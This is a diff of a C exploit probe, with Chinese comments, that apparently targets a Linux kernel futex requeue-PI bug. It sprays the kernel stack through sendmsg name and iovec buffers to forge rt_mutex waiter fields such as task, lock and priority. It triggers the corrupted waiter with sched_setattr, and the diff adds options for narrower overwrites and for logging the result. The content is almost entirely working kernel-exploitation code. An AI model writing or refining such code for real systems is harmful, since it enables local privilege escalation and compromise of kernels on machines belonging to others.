@@ -36,7 +36,7 @@
 
 static uint32_t f_wait, f_pi_target, f_pi_chain;
 static atomic_int waiter_ready, owner_started, waiter_entered, owner_blocked;
-static atomic_int waiter_tid, owner_tid, trigger_go, painted, stop_spin;
+static atomic_int waiter_tid, owner_tid, trigger_go, painted, stop_spin, call_done, call_ret;
 static atomic_int g_self_prio;
 
 static pthread_t g_waiter;
@@ -138,10 +138,16 @@ static void carrier_sendmsg(void) {
    *   waiter->deadline = T-0x148 = name[0x20]  */
   int sh = getenv("SHIFT") ? -8 : 0;
   { const char *po=getenv("PRIO_OFF"); if(po) sh = (int)strtol(po,NULL,0) - 0x18; }  /* PRIO_OFF 直接指定 name 字节偏移 */
-  memcpy(name + 0x08 + sh, &task, 8);
-  memcpy(name + 0x10 + sh, &lock, 8);
-  memcpy(name + 0x18 + sh, &prio, 8);
-  memcpy(name + 0x20 + sh, &dl, 8);
+  if (getenv("ONLY_PRIO")) {
+    /* 外科手术式：只写 prio 一个 qword，保留 tree_entry/pi_tree_entry/
+     * task/lock 的原始残留值，避免 rb_erase_cached 踩到被我们改坏的 rb_node */
+    memcpy(name + 0x18 + sh, &prio, 8);
+  } else {
+    memcpy(name + 0x08 + sh, &task, 8);
+    memcpy(name + 0x10 + sh, &lock, 8);
+    memcpy(name + 0x18 + sh, &prio, 8);
+    memcpy(name + 0x20 + sh, &dl, 8);
+  }
 
   struct iovec iov[8];
   memset(iov, 0, sizeof(iov));
@@ -149,6 +155,13 @@ static void carrier_sendmsg(void) {
     /* 把 qword 139 铺满 name（prio 是 qword 的低 32 位，任何 8 字节对齐的
      * prio 槽落在这里都会读到 139）*/
     for (int i = 0; i + 8 <= (int)sizeof(name); i += 8) { name[i] = 0x8b; }
+  }
+  if (getenv("IOV139")) {
+    /* 只铺 iovstack 段 [T-0x1e8, T-0x169]：8 个 iovec 全部写成 32 位 139 模式
+     * ⇒ 该区间内任意 4 字节对齐位置读到的 int 都是 139。name 不动（namelen=0）*/
+    const uint64_t pat = 0x0000008B0000008BULL;
+    for (int i = 0; i < 8; i++) { iov[i].iov_base = (void *)(uintptr_t)pat; iov[i].iov_len = pat; }
+    mh_msg_namelen_wide = 2;   /* 2 = 不拷 name */
   }
   if (getenv("WIDE139W")) {
     /* 整窗铺 32 位 139：qword = 0x0000008B0000008B
@@ -174,7 +187,7 @@ static void carrier_sendmsg(void) {
   struct msghdr mh;
   memset(&mh, 0, sizeof(mh));
   mh.msg_name = name;
-  mh.msg_namelen = mh_msg_namelen_wide ? 128 : 40;
+  mh.msg_namelen = (mh_msg_namelen_wide == 2) ? 0 : (mh_msg_namelen_wide ? 128 : 40);
   mh.msg_iov = iov;
   mh.msg_iovlen = 8;
 
@@ -209,7 +222,7 @@ static void *waiter_thread(void *arg) {
   long w = futex_op(&f_wait, FUTEX_WAIT_REQUEUE_PI, 0, &ts, &f_pi_target, 0);
   fprintf(stderr, "[probe] waiter WAIT_REQUEUE_PI ret=%ld errno=%d -> reclaim\n", w, errno);
 
-  {
+  if (!getenv("NOSTAT")) {
     char pth[64], b2[512]; snprintf(pth,sizeof(pth),"/proc/self/task/%d/stat",(int)syscall(SYS_gettid));
     FILE *f2=fopen(pth,"r");
     if(f2){ if(fgets(b2,sizeof(b2),f2)){ char *rp=strchr(b2,')'); if(rp){ int st,pp,pg,se,tt,tg,fl,mf,cmf,maf,cmaf,ut,stm,cut,cst,prio,nice;
@@ -240,6 +253,12 @@ static void *owner_thread(void *arg) {
 
 static void *consumer_thread(void *arg) {
   (void)arg;
+  { /* 基线：触发之前对同一 tid 打一次 sched_setattr，验证 API 本身不卡 */
+    int t0 = atomic_load(&waiter_tid);
+    errno = 0;
+    int r0 = sched_setattr_pol(t0, SCHED_NORMAL, 1);
+    fprintf(stderr, "[probe] PRE sched_setattr(tid=%d nice=1) ret=%d errno=%d\n", t0, r0, errno);
+  }
   while (!atomic_load(&painted)) __asm__ volatile("yield" ::: "memory");
   if (getenv("NO_TRIGGER")) { fprintf(stderr, "[probe] trigger SKIPPED (control)\n"); for (;;) pause(); }
   int tid = atomic_load(&waiter_tid);
@@ -256,6 +275,7 @@ static void *consumer_thread(void *arg) {
     }
     errno = 0;
     int r = sched_setattr_pol(tid, pol, nices[i & 1]);
+    atomic_store(&call_ret, r); atomic_store(&call_done, 1);
     if (i < 6 || (i % 20000) == 0)
       fprintf(stderr, "[probe] sched_setattr(tid=%d nice=%d) #%d ret=%d errno=%d\n",
               tid, nices[i & 1], i, r, errno);
@@ -296,6 +316,10 @@ int main(void) {
     if (atomic_load(&painted)) break;
     usleep(1000);
   }
+  int waited = 0;
+  while (!atomic_load(&call_done) && waited < 2000) { usleep(1000); waited++; }
+  fprintf(stderr, "[probe] VERDICT: painted=%d call_returned=%d ret=%d (waited %dms)\n",
+          atomic_load(&painted), atomic_load(&call_done), atomic_load(&call_ret), waited);
   {
     char path[64], buf[512];
     snprintf(path, sizeof(path), "/proc/self/task/%d/stat", atomic_load(&waiter_tid));
@@ -311,5 +335,6 @@ int main(void) {
   usleep(800000);
   atomic_store(&stop_spin, 1);
   fprintf(stderr, "[probe] SURVIVED: chain not entered\n");
+  if (getenv("HOLD")) for (;;) pause();   /* 保持悬空状态，不碰 mutex，便于外部判定 */
   _exit(0);
 }
